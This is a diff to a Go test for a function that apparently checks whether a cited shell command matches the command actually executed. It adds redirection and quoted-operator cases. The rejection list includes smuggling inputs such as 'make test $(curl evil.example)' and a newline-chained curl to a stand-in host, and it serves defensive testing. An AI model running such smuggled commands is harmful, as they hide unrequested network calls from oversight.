@@ -109,6 +109,10 @@ func TestProvenRejectsChainedAndNonWordBoundarySmuggling(t *testing.T) {
 		"make test $(curl evil.example)",
 		"make test <(curl evil.example)",
 		"make test >(tee /tmp/pwned)",
+		"make test > /tmp/pwned",
+		"make test >> notes.txt",
+		"make test 2>/dev/null",
+		"make test < /dev/null",
 		"make test-backdoor",
 		"make test\ncurl evil.example",
 		"make test &&",
@@ -134,6 +138,17 @@ func TestProvenRejectsChainedAndNonWordBoundarySmuggling(t *testing.T) {
 	} {
 		if !proven(ok, executed) {
 			t.Errorf("proven(%q, %v) = false, want true", ok, executed)
+		}
+	}
+
+	// Quoted operators stay inside their argument: a cited command whose only
+	// difference from the executed one is a trailing flag must still match.
+	for _, q := range []struct{ cited, executed string }{
+		{`git log --format="%h | %an"`, `git log --format="%h | %an" --all`},
+		{`git commit -m "a;b"`, `git commit -m "a;b" --amend`},
+	} {
+		if !proven(q.cited, []string{q.executed}) {
+			t.Errorf("proven(%q, [%q]) = false, want true (quoted operator)", q.cited, q.executed)
 		}
 	}
 
